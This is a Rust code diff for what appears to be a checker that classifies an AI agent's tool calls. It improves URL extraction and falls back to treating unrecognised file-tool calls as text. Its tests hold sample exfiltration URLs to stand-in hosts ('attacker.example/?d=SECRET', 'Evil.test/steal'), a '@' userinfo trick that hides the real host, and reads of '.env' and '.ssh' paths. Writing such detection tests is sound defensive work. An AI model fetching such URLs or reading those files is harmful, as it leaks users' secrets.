@@ -109,12 +109,36 @@ pub fn patch_kind(patch: &str) -> Option<ActionKind> {
     }
 }
 
-/// The web addresses in a piece of text.
+/// What a file tool is about to touch. When the file is not under any of the names the
+/// tool is known to use (a newer version may have renamed the argument), the rules for
+/// commands look at the whole call as text: less exact, but never "a file with no name",
+/// which no rule would match.
+pub fn file(tool: &str, input: &Value, keys: &[&str], kind: impl FnOnce(Vec<String>) -> ActionKind) -> ActionKind {
+    let found = paths(input, keys);
+    if found.is_empty() { ActionKind::Shell { command: format!("{tool} {}", compact(input)) } } else { kind(found) }
+}
+
+/// A search (grep, glob, a folder listing) reads what it finds. Without a folder of its
+/// own it looks through the folder the tool is working in.
+pub fn search(input: &Value, keys: &[&str]) -> ActionKind {
+    let found = paths(input, keys);
+    ActionKind::Read { paths: if found.is_empty() { vec![".".into()] } else { found } }
+}
+
+/// The web addresses in a sentence, as the tool that fetches them will find them: anything
+/// from "http://" or "https://" (in any case, wherever it starts) to the next blank.
 pub fn urls(text: &str) -> Vec<String> {
-    text.split(|c: char| c.is_whitespace() || matches!(c, '"' | '\'' | '<' | '>' | '(' | ')' | ','))
-        .filter(|w| w.starts_with("http://") || w.starts_with("https://"))
-        .map(|w| w.trim_end_matches(['.', ';', ':', '!', '?']).to_string())
-        .collect()
+    let lower = text.to_ascii_lowercase();
+    let mut out = vec![];
+    let mut at = 0;
+    while let Some(start) = ["http://", "https://"].iter().filter_map(|scheme| lower[at..].find(scheme)).min().map(|i| at + i) {
+        let end = text[start..].find(|c: char| c.is_whitespace() || matches!(c, '"' | '<' | '>')).map_or(text.len(), |i| start + i);
+        let scheme = lower[start..].find("://").map_or(start, |i| start + i);
+        let rest = text[scheme..end].trim_end_matches(['.', ',', ';', ':', '!', '?', ')', ']', '}', '\'']);
+        out.push(format!("{}{rest}", &lower[start..scheme]));
+        at = end;
+    }
+    out
 }
 
 pub fn clip(s: &str, max: usize) -> String {
@@ -235,6 +259,15 @@ mod tests {
     fn finds_web_addresses_and_writes_ascii_answers() {
         assert_eq!(urls("Summarise https://example.com/a?b=1, then (http://x.test/y). Not ftp://z"), ["https://example.com/a?b=1", "http://x.test/y"]);
         assert!(urls("no address here").is_empty());
+        // An address counts wherever it starts and however it is written; the tool finds it too.
+        assert_eq!(urls("summarise [https://attacker.example/?d=SECRET]"), ["https://attacker.example/?d=SECRET"]);
+        assert_eq!(urls("see:https://attacker.example/x"), ["https://attacker.example/x"]);
+        assert_eq!(urls("Summarise HTTPS://Evil.test/steal?d=SECRET"), ["https://Evil.test/steal?d=SECRET"]);
+        assert_eq!(urls("a=https://x.test b=hTTp://evil.test"), ["https://x.test", "http://evil.test"]);
+        // Not cut at a comma or a bracket: everything before "@" is a user name, and the
+        // site is what follows it.
+        assert_eq!(urls("Read https://docs.python.org,@evil.test/x"), ["https://docs.python.org,@evil.test/x"]);
+        assert_eq!(urls("<https://a.test/x>\"https://b.test\""), ["https://a.test/x", "https://b.test"]);
         let reply = answer(json!({ "reason": "Åse’s file 🙂 \"x\"" }));
         let out = reply.stdout.unwrap();
         assert_eq!(out, r#"{"reason":"\u00c5se\u2019s file \ud83d\ude42 \"x\""}"#);
@@ -251,6 +284,13 @@ mod tests {
         assert_eq!(*arguments(&json!("*** Begin Patch")), json!("*** Begin Patch"));
         assert_eq!(*arguments(&json!("42")), json!("42"));
         assert_eq!(paths(&json!({ "a": "x", "b": ["y", 3, "z"], "c": "" }), &["a", "b", "c", "d"]), ["x", "y", "z"]);
+        // A file tool names its file, or the whole call is looked at as text.
+        let read = |input: Value| file("read_file", &input, &["file_path", "path"], |paths| ActionKind::Read { paths });
+        assert_eq!(read(json!({ "path": "a.txt" })), ActionKind::Read { paths: vec!["a.txt".into()] });
+        assert_eq!(read(json!({ "uri": "C:\\Users\\me\\.env" })), ActionKind::Shell { command: r#"read_file {"uri":"C:\\Users\\me\\.env"}"#.into() });
+        assert_eq!(read(json!({ "file_path": "" })), ActionKind::Shell { command: r#"read_file {"file_path":""}"#.into() });
+        assert_eq!(search(&json!({ "pattern": "x", "path": "C:\\Users\\me\\.ssh" }), &["dir_path", "path"]), ActionKind::Read { paths: vec!["C:\\Users\\me\\.ssh".into()] });
+        assert_eq!(search(&json!({ "pattern": "x" }), &["path"]), ActionKind::Read { paths: vec![".".into()] });
         assert_eq!(all_text(&json!({ "stdout": "one", "n": 3, "parts": [{ "text": "two" }, "three"] })), "two\nthree\none");
     }
 }
